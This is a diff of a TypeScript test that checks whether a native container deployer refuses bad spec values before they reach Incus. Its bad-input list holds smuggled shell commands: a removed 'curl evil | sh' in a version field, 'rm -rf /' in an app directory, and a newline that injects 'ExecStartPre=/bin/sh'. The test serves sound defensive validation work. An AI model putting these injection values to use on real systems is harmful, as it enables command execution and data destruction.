@@ -612,7 +612,7 @@ test('the platform secret writer never creates world-writable directories', () =
 
 // ─── Native deployer boundary ───────────────────────────────
 
-test('a bad Node version or app directory is refused at the native deployer before Incus', async () => {
+test('a bad app directory or runtime is refused at the native deployer before Incus', async () => {
   const incus = fakeIncus({});
   const deployer = loadModule('lib/infrastructure/lxd-deployer.ts', {
     '../incus/server': { incusRequest: incus.incusRequest },
@@ -622,11 +622,10 @@ test('a bad Node version or app directory is refused at the native deployer befo
   });
   const spec = { name: 'notes', displayName: 'Notes', containerName: 'app-notes', image: 'debian/13',
     imageServer: 'https://images.linuxcontainers.org', imageProtocol: 'simplestreams',
-    nodeVersion: '22.x', appDir: '/opt/app', port: 3000 };
+    appDir: '/opt/app', port: 3000 };
   deployer.assertMarketNativeSpec(spec);
   const bad = [
-    { nodeVersion: '22.x; curl evil | sh' }, { nodeVersion: '18.x' }, { nodeVersion: '22' },
-    { appDir: '/opt/app; rm -rf /' }, { appDir: 'app' }, { appDir: '/srv/app' },
+    { bundledNode: true }, { appDir: '/opt/app; rm -rf /' }, { appDir: 'app' }, { appDir: '/srv/app' },
     { postInstallCommands: ['id'] }, { entryFile: '../x.js' }, { runtime: 'bun' },
     { displayName: 'Notes\nExecStartPre=/bin/sh' }, { containerName: 'app_notes' },
   ];
